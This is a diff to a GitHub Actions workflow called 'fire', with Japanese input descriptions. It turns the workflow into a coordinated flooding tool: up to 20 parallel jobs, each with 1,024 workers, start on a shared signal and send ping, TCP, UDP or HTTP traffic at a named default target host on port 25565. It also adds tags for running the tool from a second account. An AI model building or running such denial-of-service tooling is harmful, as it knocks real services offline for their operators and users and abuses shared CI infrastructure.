@@ -3,10 +3,30 @@ name: fire
 on:
   workflow_dispatch:
     inputs:
-      duration:
-        description: "最初の一斉攻撃の秒数（0 なら待機のみ）"
+      mode:
+        description: "攻撃モード (ping / tcp / udp / http)"
         required: false
-        default: "60"
+        default: "ping"
+      host:
+        description: "攻撃先ホスト名 (例 24san.org)"
+        required: false
+        default: "24san.org"
+      ip:
+        description: "攻撃先IP (空なら host を DNS 解決)"
+        required: false
+        default: ""
+      port:
+        description: "ポート"
+        required: false
+        default: "25565"
+      bytes:
+        description: "1回で送るバイト数 (tcp/udp/http)"
+        required: false
+        default: "5000"
+      duration:
+        description: "最初の自動攻撃の秒数 (0=待機のみ)"
+        required: false
+        default: "0"
       lead:
         description: "合図から開始までの待ち秒"
         required: false
@@ -15,6 +35,10 @@ on:
         description: "起動するワーカー数 (1-20)"
         required: false
         default: "20"
+      tag:
+        description: "worker名の接頭辞 (1垢目 A / 2垢目 B)"
+        required: false
+        default: "A"
       listen_minutes:
         description: "待機し続ける分数 (最大350)"
         required: false
@@ -43,8 +67,7 @@ jobs:
           WANT=$((10#$WANT))
           if [ "$WANT" -lt 1 ]; then WANT=1; fi
           if [ "$WANT" -gt 20 ]; then WANT=20; fi
-          LIST=$(seq -s, 1 "$WANT")
-          echo "matrix={\"i\":[$LIST]}" >> "$GITHUB_OUTPUT"
+          echo "matrix={\"i\":[$(seq -s, 1 "$WANT")]}" >> "$GITHUB_OUTPUT"
 
   worker:
     needs: clock
@@ -60,8 +83,14 @@ jobs:
           START: ${{ needs.clock.outputs.start }}
           DURATION: ${{ github.event.inputs.duration }}
           WORKER: ${{ matrix.i }}
+          TAG: ${{ github.event.inputs.tag }}
           LISTEN_MINUTES: ${{ github.event.inputs.listen_minutes }}
-          WORKERS: "512"
+          MODE: ${{ github.event.inputs.mode }}
+          HOST: ${{ github.event.inputs.host }}
+          TARGET_IP: ${{ github.event.inputs.ip }}
+          PORT: ${{ github.event.inputs.port }}
+          BYTES: ${{ github.event.inputs.bytes }}
+          WORKERS: "1024"
         run: |
           DURATION=${DURATION:-0}
           LISTEN_MINUTES=${LISTEN_MINUTES:-330}
